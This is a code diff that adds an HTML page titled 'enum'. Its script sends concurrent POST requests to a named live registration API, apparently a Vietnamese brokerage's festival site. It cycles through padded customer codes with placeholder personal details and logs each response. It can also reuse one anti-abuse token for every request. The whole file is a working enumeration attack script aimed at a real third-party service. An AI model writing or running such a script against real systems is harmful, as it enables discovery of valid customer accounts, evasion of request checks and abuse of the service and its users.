@@ -1,0 +1,35 @@
+<!doctype html><html><head><meta charset="utf-8"><title>enum</title></head>
+<body><pre id="out">start</pre><div id="done"></div>
+<script>
+const API='https://festival.vps.com.vn/ipo-festival-be/registration/submit';
+const q=new URLSearchParams(location.search);
+const FROM=parseInt(q.get('from')||'1',10), TO=parseInt(q.get('to')||'20',10);
+const PAD=parseInt(q.get('pad')||'6',10);
+const NAME=q.get('name')||'Nguyen Van Test';
+const PHONE=q.get('phone')||'0900000000';
+const EMAIL=q.get('email')||'test@example.com';
+const REUSE=q.get('reuse')==='1';
+const CONC=parseInt(q.get('conc')||'3',10);
+const out=document.getElementById('out');
+const log=s=>{out.textContent+=s+'\n';};
+const rid=()=>{const d=new Date().toISOString().slice(0,10);const u=crypto.randomUUID();return d+'_'+u;};
+(async()=>{
+ let toks=[];
+ try{toks=await (await fetch('tokens.json?t='+Date.now())).json();}catch(e){log('TOKENS_ERR '+e.message);}
+ log('tokens='+toks.length+' reuse='+REUSE+' range='+FROM+'-'+TO);
+ const codes=[];for(let i=FROM;i<=TO;i++)codes.push(String(i).padStart(PAD,'0'));
+ let idx=0, ti=0;
+ const worker=async()=>{while(idx<codes.length){const c=codes[idx++];
+   const tok=REUSE?toks[0]:toks[ti++%toks.length];
+   const body={custName:NAME,email:EMAIL,phone:PHONE,custCode:c,token:tok};
+   let r='ERR';
+   for(let a=0;a<3;a++){try{
+     const ctl=new AbortController();const t=setTimeout(()=>ctl.abort(),20000);
+     const res=await fetch(API,{method:'POST',headers:{'Content-Type':'application/json','X-REQUEST-ID':rid(),'X-CHANNEL':'LP','X-LANGUAGE':'vi'},body:JSON.stringify(body),signal:ctl.signal});
+     clearTimeout(t);const j=await res.json();r=(j.rc||'?')+'|'+(j.rs||'');break;
+   }catch(e){r='ERR:'+e.name;await new Promise(x=>setTimeout(x,1500));}}
+   log('RESULT '+c+' '+r);}};
+ await Promise.all(Array.from({length:CONC},worker));
+ log('ALLDONE');
+})();
+</script></body></html>
